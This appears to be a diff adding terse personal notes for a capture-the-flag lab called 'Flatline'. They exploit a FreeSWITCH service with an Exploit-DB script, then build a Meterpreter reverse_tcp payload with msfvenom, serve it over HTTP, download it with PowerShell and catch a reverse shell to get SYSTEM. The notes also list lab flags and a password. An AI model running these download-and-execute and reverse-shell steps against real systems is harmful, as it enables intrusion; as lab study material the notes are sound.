@@ -1,0 +1,54 @@
+Flatline: ------------------------------------------------------------------------------------------------------
+----------------------------------------------------------------------------------------------------------------
+
+nc <Attack_IPv4_Address> 8021
+# searchsploit freeswitch
+
+1. /usr/share/exploitdb/exploits/windows/remote/47799.txt
+
+# 'cp /usr/share/exploitdb/exploits/windows/remote/47799.txt .'
+# ls
+# cat 47799.txt
+# nano freeswitchexploit.py
+# chmod 777 freeswitchexploit.py
+# ./freeswitchexploit.py <Attack_IPv4_Address> <commands = ['whoami','dir', 
+  'dir C:\Users\Nekrotic\Desktop','type C:\Users\Nekrotic\Desktop\{}'.format(userRootFlagFileName)] >
+ 
+ 2. user.txt USER FLAG: 
+ - THM{64bca0843d535fa73eecdc59d27cbe26}
+ 
+ 3. root.txt ROOT FLAG:
+ - Error: No reply
+
+USERNAME: nekrotic
+PASSWORD: P@ssword123
+
+4. Option a.
+   i. xfreerdp /v:<AttackIPv4Address> /u:nekrotic /p:P@ssword123
+      - Trust Certificate: y
+	  
+   ii. External RDP Server for "C:\Users\Nekrotic >" 'net user nekrotic' > LAG Administrators, Groups
+   
+   iii. root.txt > properties 
+    - Settings > Select User or Group > Ernter object name to select 'nekrotic' > OK Button
+   Option b. 
+   i. msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<Attack_IPv4_Address> LPORT=1234 -f exe > payload.exe
+   ii. python3 -m http.server 8000
+   iii.  python3 freeswitchexploit.py <Attack_IPv4_Address> 'powershell Invoke-WebRequest 
+         -URI 'http://<Attack_IPv4_Address>:8000/payload.exe' -o 'C:\Users\Nekrotic\Desktop\payload.exe' 
+   iv. Repeat ii., then #msfconsole; 
+   msf6 > use /multi/handler 
+   msf6 exploit(...) > set LHOST <Attack_IPv4_Address>
+                       set LPORT 1234 
+					   set Payload 'windows/x64/meterpreter/reverse_tcp'
+					   run
+   - meterpreter > getuid
+                   getsystem
+                   getuid
+                   cd ..\..\Users\nekrotic\desktop
+                   ls
+                   cat root.txt
+
+    5. ROOT FLAG Meterpreter root.txt on LHOST, LPORT, getsystem meterpreter shell terminal by Linux/Ubuntu CLI:
+	- THM{8c8bc5558fOf3f8060d00ca231a9fb5e}
+ 
